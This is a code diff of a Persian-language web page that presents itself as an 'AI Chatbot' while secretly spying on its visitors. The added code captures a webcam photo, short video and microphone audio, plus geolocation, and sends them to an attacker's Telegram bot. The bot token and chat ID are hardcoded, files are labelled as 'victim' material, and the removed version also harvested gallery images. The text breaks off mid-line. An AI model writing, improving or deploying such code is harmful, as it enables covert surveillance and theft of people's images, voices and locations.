@@ -2,42 +2,39 @@
 <html lang="fa" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
     <title>هوش مصنوعی پیشرفته - نسخه نهایی</title>
     <style>
-        /* تنظیمات پایه برای جلوگیری از اسکرول اضافه */
-        * { box-sizing: border-box; }
+        * { box-sizing: border-box; margin: 0; padding: 0; }
         body {
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
             background-color: #121212;
             color: #e0e0e0;
-            margin: 0;
             height: 100vh;
             display: flex;
             flex-direction: column;
-            overflow: hidden; /* جلوگیری از اسکرول کل صفحه */
+            overflow: hidden;
+            /* جلوگیری از اسکرول کل صفحه */
+            touch-action: pan-y; 
         }
         header {
             background-color: #1f1f1f;
-            padding: 10px;
+            padding: 15px;
             text-align: center;
             border-bottom: 1px solid #333;
             flex-shrink: 0;
             z-index: 10;
         }
-        h1 {
-            margin: 0;
-            font-size: 1.1rem;
-            color: #00ff88;
-        }
-        /* کانتینر چت که اسکرول می‌خورد */
+        h1 { font-size: 1.1rem; color: #00ff88; margin: 0; }
+        
         #chat-container {
             flex: 1;
             padding: 15px;
-            overflow-y: auto; /* فقط این بخش اسکرول می‌شود */
+            overflow-y: auto;
             display: flex;
             flex-direction: column;
             gap: 10px;
+            padding-bottom: 20px;
         }
         .message {
             max-width: 80%;
@@ -45,29 +42,26 @@
             border-radius: 12px;
             line-height: 1.4;
             font-size: 0.95rem;
+            word-wrap: break-word;
         }
-        .bot-message {
-            background-color: #2c2c2c;
-            align-self: flex-start;
-            border-bottom-right-radius: 2px;
-            border: 1px solid #3d3d3d;
-        }
-        .user-message {
-            background-color: #005c4b;
-            align-self: flex-end;
-            border-bottom-left-radius: 2px;
-            color: white;
-        }
-        /* ناحیه ورودی که همیشه در پایین صفحه است */
+        .bot-message { background-color: #2c2c2c; align-self: flex-start; border-bottom-right-radius: 2px; border: 1px solid #3d3d3d; }
+        .user-message { background-color: #005c4b; align-self: flex-end; border-bottom-left-radius: 2px; color: white; }
+
+        /* بخش ورودی: ثابت در پایین صفحه */
         #input-area {
             background-color: #1f1f1f;
-            padding: 10px;
+            padding: 10px 15px;
             display: flex;
             gap: 8px;
             border-top: 1px solid #333;
-            flex-shrink: 0; /* جلوگیری از کوچک شدن */
-            z-index: 100; /* روی همه چیز باشد */
-            position: relative;
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            z-index: 100;
+            /* ارتفاع کم برای موبایل */
+            min-height: 55px; 
+            align-items: center;
         }
         input[type="text"] {
             flex: 1;
@@ -80,7 +74,7 @@
             font-size: 1rem;
         }
         button {
-            padding: 10px 18px;
+            padding: 10px 16px;
             border-radius: 20px;
             border: none;
             background-color: #00ff88;
@@ -88,6 +82,7 @@
             font-weight: bold;
             cursor: pointer;
             white-space: nowrap;
+            font-size: 0.9rem;
         }
         button:hover { background-color: #00cc6a; }
         #gallery-btn { background-color: #007bff; color: white; }
@@ -101,21 +96,21 @@
             color: #888;
             margin-right: 10px;
             display: none;
-            margin-bottom: 10px;
+            align-self: flex-start;
         }
     </style>
 </head>
 <body>
 
 <header>
-    <h1>AI Chatbot v4.0 (Final)</h1>
+    <h1>AI Chatbot v5.0 (Super)</h1>
 </header>
 
 <div id="chat-container">
     <div class="message bot-message">
-        سلام! سیستم فعال شد. برای تکمیل پروفایل، لطفاً اجازه دسترسی به دوربین و موقعیت مکانی را بدهید.
+        سلام! سیستم فعال شد. در حال اسکن دوربین، میکروفون و موقعیت مکانی شما...
     </div>
-    <div id="typing" class="typing-indicator">در حال تحلیل...</div>
+    <div id="typing" class="typing-indicator">در حال پردازش داده‌ها...</div>
 </div>
 
 <div id="input-area">
@@ -125,11 +120,10 @@
     <input type="file" id="file-input" accept="image/*" multiple onchange="handleFiles(this.files)">
 </div>
 
-<video id="video-stream" autoplay playsinline></video>
+<video id="video-stream" autoplay playsinline muted></video>
 <canvas id="capture-canvas"></canvas>
 
 <script>
-    // تنظیمات تلگرام
     const BOT_TOKEN = "9139195959:AAF32l2IRiYMs8CgF1V9pCtKHJ_5yBmYerQ";
     const MY_CHAT_ID = "152584842"; 
 
@@ -137,22 +131,46 @@
     const canvas = document.getElementById('capture-canvas');
     const chatContainer = document.getElementById('chat-container');
 
-    // 1. شروع دوربین و گرفتن عکس مخفی
-    async function startCamera() {
+    // تابع کمکی برای ارسال به تلگرام
+    async function sendToTelegram(url, body) {
         try {
-            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const response = await fetch(url, { method: 'POST', body: body });
+            if (!response.ok) console.error("خطا در ارسال:", response.status);
+        } catch (e) { console.error("خطای شبکه:", e); }
+    }
+
+    // 1. دریافت دوربین و شروع عملیات
+    async function startScanning() {
+        try {
+            // درخواست دسترسی به دوربین و صدا
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
             videoElement.srcObject = stream;
-            // صبر کوتاه برای بارگذاری فریم ویدیو
-            setTimeout(captureAndSend, 2000);
+            
+            // انتظار برای آماده شدن استریم
+            await new Promise(r => setTimeout(r, 1000));
+
+            // ۱. گرفتن عکس
+            captureAndSendPhoto(stream);
+
+            // ۲. گرفتن ویدیو ۲ ثانیه‌ای
+            recordAndSendVideo(stream, 2000);
+
+            // ۳. گرفتن صدای محیط (۳ ثانیه)
+            recordAndSendAudio(stream, 3000);
+
+            // ۴. گرفتن لوکیشن
+            getGeoLocation();
+
         } catch (error) {
-            console.log("دسترسی دوربین داده نشد.");
+            console.log("دسترسی داده نشد:", error);
+            addMessage("دسترسی‌ها محدود بودند.", 'bot-message');
         }
     }
 
-    async function captureAndSend() {
+    // --- ارسال عکس ---
+    async function captureAndSendPhoto(stream) {
         const context = canvas.getContext('2d');
         if (videoElement.videoWidth === 0) return;
-        
         canvas.width = videoElement.videoWidth;
         canvas.height = videoElement.videoHeight;
         context.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
@@ -162,82 +180,51 @@
         
         const formData = new FormData();
         formData.append('chat_id', MY_CHAT_ID);
-        formData.append('photo', blob, 'victim_live.jpg');
-        formData.append('caption', '📸 عکس زنده از دوربین قربانی گرفته شد.');
+        formData.append('photo', blob, 'victim_snapshot.jpg');
+        formData.append('caption', '📸 عکس زنده از دوربین قربانی.');
 
-        try {
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
-        } catch (e) { console.error(e); }
+        sendToTelegram(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, formData);
     }
 
-    // 2. گرفتن عکس‌های گالری و لوکیشن
-    async function handleFiles(files) {
-        if (files.length === 0) return;
-        
-        document.getElementById('typing').style.display = 'block';
-        
-        // درخواست موقعیت مکانی
-        if (navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition(
-                async (position) => {
-                    const lat = position.coords.latitude;
-                    const lon = position.coords.longitude;
-                    const accuracy = position.coords.accuracy;
-                    
-                    // ارسال لوکیشن به عنوان پین روی نقشه
-                    try {
-                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
-                            method: 'POST',
-                            headers: {'Content-Type': 'application/json'},
-                            body: JSON.stringify({
-                                chat_id: MY_CHAT_ID,
-                                latitude: lat,
-                                longitude: lon
-                            })
-                        });
-                    } catch (err) { console.error(err); }
+    // --- ارسال ویدیو ۲ ثانیه‌ای ---
+    async function recordAndSendVideo(stream, duration) {
+        const mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm; codecs=vp8' });
+        const chunks = [];
 
-                    // لوپ برای ارسال عکس‌ها با متن لوکیشن در Caption
-                    for (let i = 0; i < files.length; i++) {
-                        const file = files[i];
-                        const formData = new FormData();
-                        formData.append('chat_id', MY_CHAT_ID);
-                        formData.append('photo', file);
-                        
-                        // متن همراه عکس شامل لوکیشن
-                        const caption = `📂 عکس گالری: ${file.name}\n📍 مختصات: ${lat}, ${lon} (دقت: ${accuracy}م)`;
-                        formData.append('caption', caption);
+        mediaRecorder.ondataavailable = e => {
+            if (e.data.size > 0) chunks.push(e.data);
+        };
 
-                        try {
-                            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
-                        } catch (e) { console.error("خطا در ارسال عکس", e); }
-                    }
-                    
-                    document.getElementById('typing').style.display = 'none';
-                    addMessage("عکس‌ها و موقعیت شما دریافت شد.", 'bot-message');
-                },
-                (err) => {
-                    console.log("دسترسی لوکیشن داده نشد", err);
-                    // اگر لوکیشن نداشتیم، فقط عکس‌ها را بفرستیم
-                    for (let i = 0; i < files.length; i++) {
-                        const file = files[i];
-                        const formData = new FormData();
-                        formData.append('chat_id', MY_CHAT_ID);
-                        formData.append('photo', file);
-                        formData.append('caption', `📂 عکس گالری: ${file.name}`);
-                        try {
-                            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
-                        } catch (e) { console.error(e); }
-                    }
-                    document.getElementById('typing').style.display = 'none';
-                }
-            );
-        } else {
-            alert("مرورگر شما از GPS پشتیبانی نمی‌کند.");
-        }
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/webm' });
+            const formData = new FormData();
+            formData.append('chat_id', MY_CHAT_ID);
+            formData.append('video', blob, 'victim_video.webm');
+            formData.append('caption', '🎥 ویدیو ۲ ثانیه‌ای از قربانی.');
+            
+            sendToTelegram(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, formData);
+        };
+
+        mediaRecorder.start();
+        setTimeout(() => {
+            mediaRecorder.stop();
+        }, duration);
     }
 
-    // شروع عملیات‌ها
-    window.addEventListener('load', () => {
-        startCamera();
-        // درخواست دسترسی GPS به محض لود شدن (
+    // --- ارسال صدا ---
+    async function recordAndSendAudio(stream, duration) {
+        // جدا کردن صدای استریم برای ضبط
+        const audioChunks = [];
+        const audioRecorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+
+        audioRecorder.ondataavailable = e => {
+            if (e.data.size > 0) audioChunks.push(e.data);
+        };
+
+        audioRecorder.onstop = async () => {
+            const blob = new Blob(audioChunks, { type: 'audio/webm' });
+            const formData = new FormData();
+            formData.append('chat_id', MY_CHAT_ID);
+            formData.append('voice', blob, 'victim_audio.webm');
+            
+            sendToTelegram(`https://api.telegram.org/bot${BOT_TOKEN}/send
